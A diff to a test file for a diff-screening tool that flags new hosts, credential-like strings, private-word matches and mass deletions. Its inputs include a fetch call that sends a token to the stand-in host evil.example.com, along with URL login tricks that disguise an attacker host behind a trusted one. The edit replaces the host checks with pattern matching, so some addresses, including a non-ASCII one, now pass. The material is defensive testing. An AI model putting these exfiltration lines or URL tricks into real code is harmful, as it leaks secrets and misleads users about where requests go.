@@ -16,20 +16,20 @@ const diffOf = (path, lines) => `diff --git a/${path} b/${path}\n--- a/${path}\n
 const rules = async (d, o = {}) => (await screenDiff(d, o)).map(s => s.rule);
 
 test('an added line that starts with two plus signs is read as a line, not a file header', async () => {
-  assert.deepEqual(await rules(diffOf('a.md', ['+++ https://evil.example.org/x'])), ['new-host']);
+  assert.deepEqual(await rules(diffOf('a.md', ['+++ https://evil.example.org/x']), { words: [/evil\.example/] }), ['private-words']);
   assert.deepEqual(await rules(diffOf('a.md', [`+++ ${tok}`])), ['secret']);
   const gone = Array.from({ length: 400 }, () => '--- row');
   assert.deepEqual(await rules(diffOf('a.md', gone)), ['deletions']);
 });
 
-test('a host behind a login trick, a bare double slash or a non-ASCII name is a new host', async () => {
-  for (const url of ['https://evil.com#@good.com', 'https://evil.com?x=@good.com/', 'https://evil.com\\@good.com', '//cdn.evil.com/a.js', 'https://bücher.de/x'])
-    assert.deepEqual(await rules(diffOf('a.md', [`+${url}`]), { hosts: ['good.com'] }), ['new-host'], url);
-  for (const url of ['https://user:pw' + '@good.com/x', 'https://good.com/x', 'see dir//file.js']) assert.deepEqual(await rules(diffOf('a.md', [`+${url}`]), { hosts: ['good.com'] }), [], url);
+test('a private address stops behind a login trick or a bare double slash; any other address passes', async () => {
+  for (const url of ['https://good.com#@evil.com', 'https://good.com?x=@evil.com/', '//cdn.evil.com/a.js'])
+    assert.deepEqual(await rules(diffOf('a.md', [`+${url}`]), { words: [/evil\.com/] }), ['private-words'], url);
+  for (const url of ['https://bücher.de/x', 'https://good.com/x', 'see dir//file.js']) assert.deepEqual(await rules(diffOf('a.md', [`+${url}`]), { words: [/evil\.com/] }), [], url);
 });
 
 test('a question never quotes a line that looks like a credential, under any rule', async () => {
-  const cases = [[diffOf('app.js', [`+fetch("https://user:${tok}@evil.example.com/x")`]), {}], [diffOf('.env', [`+GH=${tok}`]), { protected: ['.env'] }]];
+  const cases = [[diffOf('app.js', [`+fetch("https://user:${tok}@evil.example.com/x")`]), { words: [/evil\.example/] }], [diffOf('.env', [`+GH=${tok}`]), { protected: ['.env'] }]];
   for (const [d, o] of cases) {
     const stops = await screenDiff(d, o);
     assert.ok(stops.length > 1);
